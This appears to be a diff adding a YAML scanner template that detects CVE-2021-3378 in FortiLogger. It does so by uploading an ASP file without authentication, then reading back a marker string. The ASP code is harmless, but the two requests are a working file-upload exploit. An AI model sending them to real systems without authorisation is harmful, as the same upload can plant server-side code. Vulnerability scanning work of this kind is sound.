@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3163
+CVEId: CVE-2021-3378
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Config/SaveUploadedHotspotLogoFile
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=00content0boundary00
+      X-Requested-With: XMLHttpRequest
+    PostData: "--00content0boundary00\r\nContent-Disposition: form-data; name=\"file\"; filename=\"logohotspot.asp\"\r\nContent-Type: image/png\r\n\r\n<% Response.Write(\"tsstest123\") %>\r\n--00content0boundary00--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /Assets/temp/hotspot/img/logohotspot.asp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - asp
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: FortiLogger未授权任意文件上传漏洞（CVE-2021-3378）
+    Description: |-
+      FortiLogger是一个基于Web的日志记录和报告软件，专门为在Windows操作系统上运行的FortiGate防火墙而设计。它包含即时状态跟踪，日志记录，搜索/过滤，报告和热点等功能。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文MSF exploit说明：POST /Config/SaveUploadedHotspotLogoFile 无需认证上传，文件以固定名 logohotspot.<扩展名> 存到 Web 目录 /Assets/temp/hotspot/img（原文指明该路径）；第二步读回该文件，响应含写入的标记串（公知利用特征）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: FortiLogger未授权任意文件上传漏洞（CVE-2021-3378）
+  en:
+    Name: FortiLogger Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: FortiLogger
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2021-3378
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
